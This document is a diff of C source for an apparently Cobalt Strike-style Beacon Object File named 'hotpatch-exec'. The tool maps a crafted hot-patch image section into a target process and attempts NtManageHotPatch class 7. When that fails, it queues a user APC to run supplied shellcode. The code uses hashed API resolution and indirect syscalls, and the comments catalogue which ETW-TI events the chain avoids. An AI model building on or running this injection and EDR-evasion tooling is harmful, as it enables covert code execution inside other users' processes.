@@ -1,29 +1,38 @@
 /*
- * hotpatch-exec -- Cross-process code execution via kernel hot-patch application.
+ * hotpatch-exec -- Cross-process shellcode execution via a hot-patch image
+ * section and a user APC. The kernel hot-patch apply (class 7) is attempted
+ * first; on build 26300 it fails, and the BOF falls back to APC injection.
  *
- * Novel primitive chain (3 undocumented behaviors):
+ * What NtManageHotPatch does and does not allow:
  *
- *   1. NtManageHotPatch with HotPatchCreatePatchSection (class 10) creates
- *      a kernel section object for a hot-patch PE image. The kernel parses
- *      IMAGE_HOT_PATCH_INFO but does NOT enforce Authenticode signing or
- *      CI policy on the patch PE (confirmed by Signal Labs, re-confirmed
- *      via BN on ntoskrnl!MiHotPatchCreatePatchSection). Any validly-
- *      structured PE with correct hot-patch metadata is accepted.
+ *   1. NtManageHotPatch class 10 (ManageHotPatchCreatePatchSection,
+ *      MiCreatePatchSectionRequest) creates a kernel image section only for
+ *      a patch already registered for the base image, and returns
+ *      STATUS_PATCH_NOT_REGISTERED otherwise. Registration (class 0 or
+ *      class 3) requires SeLoadDriverPrivilege. At registration the patch
+ *      file is opened at signing level 0, so a privileged caller can
+ *      register an unsigned patch PE and then map it (reported by Signal
+ *      Labs). Class 10 does not accept an arbitrary PE from an
+ *      unprivileged caller.
  *
- *   2. NtManageHotPatch with HotPatchApplyImagePatch (class 7) performs
- *      atomic function prologue rewriting in the target process from ring 0.
- *      The kernel modifies executable pages via MiApplyHotPatchToImage
- *      during a cross-processor IPI synchronization window. No user-mode
- *      NtProtectVirtualMemory call is emitted. This bypasses:
- *      - User-mode W^X enforcement (PAGE_EXECUTE_READWRITE never requested)
- *      - CIG (Code Integrity Guard) on code page modifications
- *      - NtProtectVirtualMemory ETW-TI events
- *      - Inline hooks on NtProtectVirtualMemory / VirtualProtect
+ *   2. NtManageHotPatch class 7 (ManageHotPatchApplyImagePatch,
+ *      MiApplyImageHotPatchRequest) rewrites function prologues from ring 0
+ *      through a system-space mapping of the image pages. No user-mode
+ *      NtProtectVirtualMemory call is emitted, and PAGE_EXECUTE_READWRITE is
+ *      never requested, so the write produces no PROTECTVM or WRITEVM
+ *      ETW-TI event and is not seen by an inline hook on
+ *      NtProtectVirtualMemory / VirtualProtect. The handler acts only on the
+ *      calling process (ProcessHandle must be NtCurrentProcess()) and only
+ *      on a registered patch. The BOF's call names another process and an
+ *      unregistered patch, so on build 26300 it fails and the ring-0 write
+ *      does not occur.
  *
- *   3. The hot-patch base table uses TimeDateStamp and CheckSum to match
- *      the patch to its target module. The kernel trusts these values
- *      without validating vendor provenance. Any PE whose base entry
- *      matches a loaded module's stamp/checksum is accepted as its patch.
+ *   3. The hot-patch base table uses OriginalTimeDateStamp and
+ *      OriginalCheckSum to match the patch to its target module. Matching
+ *      alone is not sufficient: the kernel applies only a patch file that is
+ *      registered for that base image, so a PE whose base entry matches a
+ *      loaded module's stamp and checksum is not accepted unless it is also
+ *      registered.
  *
  * All module/export resolution via PEB walk + DJB2 hash (zero string
  * residue). NT syscalls dispatched via Hell's Hall + indirect gadget +
@@ -33,22 +42,30 @@
  *   1. int32:  target process ID
  *   2. bin:    shellcode (position-independent, x64)
  *
- * The BOF targets ntdll.dll in the target process and redirects
- * NtTestAlert to attacker shellcode via the kernel hot-patch mechanism.
- * Execution is triggered by queuing a user APC to a thread in the
- * target process.
+ * The BOF targets ntdll.dll in the target process. When class 7 succeeds it
+ * redirects NtTestAlert to the shellcode; on build 26300 class 7 fails, so
+ * the BOF queues a user APC whose routine is the shellcode mapped into the
+ * target. The APC runs when the chosen thread next enters an alertable wait
+ * or calls NtTestAlert.
  *
- * Win11 22H2+ (build 22621+). x64 only. Requires SeDebugPrivilege.
+ * NtManageHotPatch is present from Windows 10 version 1809 onward. Read on
+ * Windows 11 build 26300 (kernel ntoskrnl.exe 10.0.26100.10248). x64 only.
+ * Requires SeDebugPrivilege.
  *
  * ETW-TI surface:
- *   - NtManageHotPatch: Microsoft-Windows-Kernel-HotPatch provider may
- *     emit events (verify via xperf on VM). No known EDR consumes them.
- *   - NtCreateFile for temp PE: standard file-create event. Mitigated by
- *     immediate deletion via FileDispositionInformation.
- *   - NtMapViewOfSection cross-process: standard section-map event.
- *   - NtQueueApcThread: standard APC-queue event.
- *   - Absent: NtProtectVirtualMemory, NtWriteVirtualMemory (the kernel
- *     performs code modification from ring 0 without these calls).
+ *   - NtManageHotPatch: build 26300 registers no Microsoft-Windows-Kernel-
+ *     HotPatch provider. The dispatcher logs class 7 as an ApplyImagePatch
+ *     event on Microsoft-Windows-Kernel-Mm, but only after the handler
+ *     runs; the BOF's request is rejected earlier, so no event is written.
+ *   - NtCreateFile for temp PE: standard file-create event. The file
+ *     remains on disk because the delete request fails while the section
+ *     is open (STATUS_CANNOT_DELETE).
+ *   - NtMapViewOfSection cross-process: the patch is an image section, which
+ *     produces no ETW-TI map-view event; it invokes the image-load notify
+ *     routines instead.
+ *   - NtQueueApcThread: QUEUEUSERAPC_REMOTE event.
+ *   - Absent: NtProtectVirtualMemory, NtWriteVirtualMemory (the chain maps a
+ *     section and queues an APC; it makes neither call).
  */
 
 #include <windows.h>
@@ -174,8 +191,8 @@ typedef struct _HP_FILE_DISPOSITION_INFO {
 /* ======================================================================
  * Hot-patch PE structure definitions
  *
- * Layout from ntimage.h (SDK) and ntoskrnl RE. Fields marked [VERIFY]
- * need confirmation via BN MCP on ntoskrnl!MiApplyHotPatchToImage.
+ * Layout from ntimage.h (SDK) and ntoskrnl RE, read on build 26300
+ * (ntoskrnl!MiApplyImageHotPatchRequest).
  * ====================================================================== */
 
 /* IMAGE_HOT_PATCH_INFO: top-level descriptor.
@@ -204,29 +221,31 @@ typedef struct _HP_IMAGE_HOT_PATCH_BASE {
     ULONG BufferOffset;            /* 0 */
 } HP_IMAGE_HOT_PATCH_BASE;
 
-/* NtManageHotPatch class 7 input (HotPatchApplyImagePatch).
+/* NtManageHotPatch class 7 input (ManageHotPatchApplyImagePatch).
  *
- * Build 26100 layout (original, 20 bytes):
+ * This BOF sends a short 20-byte buffer:
  *   HANDLE ProcessHandle;
  *   HANDLE PatchSectionHandle;
  *   ULONG  Flags;
  *
- * Build 29728 layout (32 bytes, confirmed via BN on ntoskrnl):
- *   ULONG   Version;           must be 2
- *   ULONG   Flags;             bit 0 = forward, bit 1 = reverse
- *   HANDLE  Reserved;          must be (HANDLE)-1
- *   PVOID   TargetBaseAddress; VA of target module (current process only)
- *   PVOID   PatchBaseAddress;  VA of patch image (current process only)
+ * On build 26300 the handler takes the 32-byte
+ * MANAGE_HOT_PATCH_APPLY_IMAGE_PATCH instead:
+ *   ULONG   Version;            must be 2
+ *   ULONG   Flags;              bit 0 = reverse, bit 1 = forward
+ *   HANDLE  ProcessHandle;      must be NtCurrentProcess() (-1)
+ *   PVOID   BaseImageAddress;   VA of base module (calling process only)
+ *   PVOID   PatchImageAddress;  VA of patch image (calling process only)
  *
- * On build 29728+, class 7 no longer accepts process/section handles.
- * MiApplyImageHotPatchRequestPerform looks up VADs in the calling
- * process via MiGetVadForHotPatchInProgress. Cross-process hot-patch
- * application is not supported. The BOF falls back to APC injection
- * when class 7 fails. */
+ * MiApplyImageHotPatchRequest resolves both images by their VAD in the
+ * calling process (MiGetVadForHotPatchInProgress) and applies only a
+ * patch registered for the base image; it never uses a cross-process
+ * handle. The short buffer below is rejected by the dispatcher (length
+ * and NULL ReturnLength) before the handler runs, so the BOF detects the
+ * class 7 failure and falls back to APC injection. */
 typedef struct _HP_APPLY_IMAGE_IN {
     HANDLE ProcessHandle;
     HANDLE PatchSectionHandle;
-    ULONG  Flags;              /* 1 = ApplyForwardPatches */
+    ULONG  Flags;              /* 1 = bit 0 = ApplyReversePatches */
 } HP_APPLY_IMAGE_IN;
 
 /* ======================================================================
@@ -588,10 +607,9 @@ static ULONG build_hotpatch_pe(
 
     /* Patch table (at hpt_off).
      * Format: Version, Count, then per-entry {SourceRVA, TargetRVA, Flags}.
-     * On build 29728+, class 7 uses current-process-only VAD-based
-     * resolution (MiGetVadForHotPatchInProgress), so this patch table
-     * is only exercised on builds 22621 through 26100 where class 7
-     * accepts cross-process handles. */
+     * On build 26300 the patch must be a registered patch and class 7
+     * acts only on the calling process, so this table is never exercised
+     * by the BOF: the class 7 call fails and the APC fallback runs. */
     put32(pe + hpt_off + 0x00, 1);             /* Version */
     put32(pe + hpt_off + 0x04, 1);             /* Count = 1 entry */
     put32(pe + hpt_off + 0x08, target_func_rva); /* SourceRVA in target */
@@ -612,7 +630,7 @@ static ULONG build_hotpatch_pe(
  *   3. Build hot-patch PE in heap buffer.
  *   4. Write PE to temp file.
  *   5. Create image section from file (NtCreateSection SEC_IMAGE).
- *   6. Delete temp file immediately.
+ *   6. Request temp file deletion (fails while section is open).
  *   7. Open target process.
  *   8. Map section into target process (NtMapViewOfSection).
  *   9. Apply hot-patch via NtManageHotPatch class 7.
@@ -755,9 +773,10 @@ static int do_hotpatch(SC_TABLE *sc, PVOID ntdll_base,
         goto fail;
     }
 
-    /* ---- 6. Delete temp file and close handle ----
-     * Section keeps the image data alive in the page cache.
-     * FileDispositionInformation marks the file for deletion on close. */
+    /* ---- 6. Request temp file deletion and close handle ----
+     * The image section still references the file, so the
+     * FileDispositionInformation request fails with STATUS_CANNOT_DELETE
+     * and the file remains on disk in C:\Windows\Temp. */
     {
         HP_FILE_DISPOSITION_INFO disp;
         disp.DeleteFile = TRUE;
@@ -818,20 +837,17 @@ static int do_hotpatch(SC_TABLE *sc, PVOID ntdll_base,
                  viewBase, (unsigned long long)viewSize);
 #endif
 
-    /* ---- 9. Apply hot-patch via NtManageHotPatch class 7 ----
-     * The kernel reads IMAGE_HOT_PATCH_INFO from the mapped patch PE,
-     * matches the base entry against ntdll by timestamp/checksum,
-     * and atomically rewrites the target function prologue via IPI.
-     *
-     * [VERIFY] HP_APPLY_IMAGE_IN layout on VM. If class 7 returns
-     * STATUS_INVALID_PARAMETER, the input structure needs adjustment
-     * (field order, alignment, additional fields). */
+    /* ---- 9. Attempt the hot-patch via NtManageHotPatch class 7 ----
+     * On build 26300 class 7 applies only a registered patch and only in
+     * the calling process. This cross-process, unregistered call with a
+     * short input buffer fails, so the prologue is not rewritten and the
+     * code below takes the APC fallback. */
     {
         HP_APPLY_IMAGE_IN applyIn;
         bof_zero((volatile BYTE *)&applyIn, sizeof(applyIn));
         applyIn.ProcessHandle      = hProcess;
         applyIn.PatchSectionHandle = hSection;
-        applyIn.Flags              = 1; /* ApplyForwardPatches */
+        applyIn.Flags              = 1; /* bit 0 = ApplyReversePatches */
 
         st = ISYSCALL5(&sc->mhp,
             (ULONG_PTR)HP_CLASS_APPLY_IMAGE_PATCH,
@@ -868,16 +884,17 @@ static int do_hotpatch(SC_TABLE *sc, PVOID ntdll_base,
         PVOID apc_fn;
 
         if (hotpatch_ok) {
-            /* Hot-patch succeeded: target function prologue now contains
-             * a JMP to shellcode in the mapped patch image. The APC
-             * routine is the target function's VA (same in all processes
-             * because ntdll is from KnownDlls). */
+            /* Hot-patch succeeded: the target function prologue now
+             * contains a JMP to the shellcode in the mapped patch image.
+             * The APC routine is the target function's VA (same in all
+             * processes because ntdll is mapped at the same base). */
             apc_fn = target_fn;
         } else {
-            /* Hot-patch class 7 failed (expected during initial bring-up
-             * before structure verification). Fallback: shellcode is
-             * directly mapped at viewBase + 0x1000 (.text section).
-             * Point APC directly at the shellcode address. */
+            /* Hot-patch class 7 failed: on build 26300 it applies only a
+             * registered patch in the calling process, so this
+             * cross-process, unregistered call is rejected. Fallback: the
+             * shellcode is mapped at viewBase + 0x1000 (.text section).
+             * Point the APC directly at the shellcode address. */
             apc_fn = (BYTE *)viewBase + HP_SECT_ALIGN;
         }
 
@@ -894,10 +911,12 @@ static int do_hotpatch(SC_TABLE *sc, PVOID ntdll_base,
         }
     }
 
-    /* Alert the thread to trigger APC delivery.
-     * Sets the thread's alerted flag; pending user APCs are delivered
-     * when the thread next enters an alertable wait (SleepEx,
-     * MsgWaitForMultipleObjectsEx, etc.) or calls NtTestAlert. */
+    /* Alert the thread. The thread handle was opened with
+     * THREAD_SET_CONTEXT only, not THREAD_ALERT (0x0004), so NtAlertThread
+     * returns STATUS_ACCESS_DENIED and does not itself deliver the APC. A
+     * queued user APC is delivered when the thread next enters an alertable
+     * wait (SleepEx, MsgWaitForMultipleObjectsEx, etc.) or calls
+     * NtTestAlert. */
     ISYSCALL1(&sc->at, hThread);
 
     if (hotpatch_ok)
